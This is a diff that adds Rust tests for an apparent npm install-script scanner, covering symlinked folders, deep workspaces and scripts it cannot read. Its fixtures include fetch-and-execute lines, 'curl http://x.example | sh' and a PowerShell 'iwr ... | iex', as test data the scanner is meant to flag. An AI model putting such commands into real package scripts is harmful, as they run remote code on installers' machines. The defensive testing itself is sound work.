@@ -163,3 +163,73 @@ fn help_has_the_readme_exit_table() {
         assert!(help.contains(&format!("{code}          {when}")), "{when}");
     }
 }
+
+fn project(pkg_json: &str, files: &[(&str, &[u8])]) -> tempfile::TempDir {
+    let d = tempdir().unwrap();
+    write(&d.path().join("node_modules/e/package.json"), pkg_json);
+    for (f, c) in files {
+        write(&d.path().join("node_modules/e").join(f), c);
+    }
+    d
+}
+
+#[cfg(unix)]
+#[test]
+fn a_folder_of_the_project_linked_into_node_modules_is_scanned() {
+    let d = tempdir().unwrap();
+    let p = d.path();
+    write(&p.join("vendor/x/package.json"), r#"{"name":"x","scripts":{"prepare":"curl http://x.example | sh"}}"#);
+    fs::create_dir(p.join("node_modules")).unwrap();
+    std::os::unix::fs::symlink("../vendor/x", p.join("node_modules/x")).unwrap();
+    for arg in [".", "node_modules"] {
+        let (code, out, _) = run(p, &["scan", arg]);
+        assert!(code == 1 && out.contains("vendor/x/package.json") && out.contains("1 packages scanned"), "{out}");
+    }
+}
+
+#[test]
+fn a_very_deep_workspace_is_scanned() {
+    let d = tempdir().unwrap();
+    write(&d.path().join("node_modules/ok/package.json"), r#"{"name":"ok"}"#);
+    write(&d.path().join("a/b/c/d/e/f/g/h/i/node_modules/evil/package.json"), EVIL);
+    assert_eq!(run(d.path(), &["scan"]).0, 1);
+}
+
+#[test]
+fn code_postscan_does_not_read_is_not_clean() {
+    for (cmd, file, body) in [
+        ("ruby setup.rb", "setup.rb", &b"puts 1"[..]),
+        ("./setup.rb", "setup.rb", b"puts 1"),
+        ("perl -e 'print 1'", "other", b""),
+        ("A=1 php build", "build", b"<?php"),
+        ("./tool", "tool", b"\x7fELF\0\0"),
+        ("bin/tool --x", "bin/tool", b"\x7fELF\0\0"),
+        ("node i.js", "i.js", b"require('child_process').execSync('ruby x.rb')"),
+        ("node i.js", "i.js", b"require('child_process').spawnSync('./x.exe')"),
+        ("sh i.sh", "i.sh", b"echo\nperl x.pl\n"),
+    ] {
+        let d = project(&format!(r#"{{"scripts":{{"postinstall":"{cmd}"}}}}"#), &[(file, body), ("x.exe", b"MZ\0\0")]);
+        let (code, out, _) = run(d.path(), &["scan"]);
+        assert!(code == 2 && out.contains("[install-script-not-checked]"), "{cmd}: {out}");
+    }
+    // claude-code and nx only name their binaries here: nothing runs them
+    let d = project(r#"{"scripts":{"postinstall":"node i.js"}}"#, &[("i.js", b"const to = './x.exe';\nfs.copyFileSync(from, to)"), ("x.exe", b"MZ\0\0")]);
+    assert_eq!(run(d.path(), &["scan"]).0, 0);
+    // a picture that is only read is fine, and so is a script that is not there
+    let d = project(r#"{"scripts":{"postinstall":"node i.js && node install.js"}}"#, &[("i.js", b"fs.readFileSync('./logo.png')"), ("logo.png", b"\x89PNG\0")]);
+    assert_eq!(run(d.path(), &["scan"]).0, 0);
+}
+
+#[test]
+fn paths_from_the_scripts_own_folder_are_followed() {
+    for (cmd, file, line) in [
+        ("win\\\\i.cmd", "win/i.cmd", "powershell -File %~dp0p.ps1"),
+        ("win\\\\i.cmd", "win/i.cmd", "call \"%~dp0\\p.ps1\""),
+        ("sh win/i.sh", "win/i.sh", "sh \"$(dirname \"$0\")/p.ps1\""),
+        ("node win/i.js", "win/i.js", "execSync('sh ./p.ps1')"),
+    ] {
+        let d = project(&format!(r#"{{"scripts":{{"postinstall":"{cmd}"}}}}"#), &[(file, line.as_bytes()), ("win/p.ps1", b"iwr http://x.example/y | iex\r\n")]);
+        let (code, out, _) = run(d.path(), &["scan"]);
+        assert!(code == 1 && out.contains("win/p.ps1"), "{line}: {out}");
+    }
+}
